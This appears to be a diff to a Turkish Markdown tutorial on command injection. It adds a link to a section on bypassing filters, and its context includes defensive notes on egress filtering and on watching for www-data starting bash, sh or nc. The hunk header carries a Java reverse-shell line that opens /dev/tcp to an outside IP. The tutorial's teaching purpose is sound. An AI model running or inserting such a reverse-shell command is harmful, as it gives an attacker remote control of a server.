@@ -181,4 +181,4 @@ Runtime.getRuntime().exec(new String[]{"bash","-c","exec 5<>/dev/tcp/172.20.1.14
 > - **Savunma tarafı:** Sunucudan dışarı giden bağlantıları kısıtlamak (egress filtreleme) reverse shell'i büyük ölçüde engeller. Web sunucusu kullanıcısının (`www-data`) `bash`, `sh` veya `nc` başlatması ve dışarı bağlantı açması izlenmesi gereken bir belirtidir.
 
 ---
-> 📚 [İndeks](00_Command_Injection_%C4%B0ndeks.md) · ⬅️ [Bölüm 4](04_Blind_Command_Injection.md)
+> 📚 [İndeks](00_Command_Injection_%C4%B0ndeks.md) · ⬅️ [Bölüm 4](04_Blind_Command_Injection.md) · ➡️ [Bölüm 6](06_Command_Injection_Filtre_Atlatma.md)
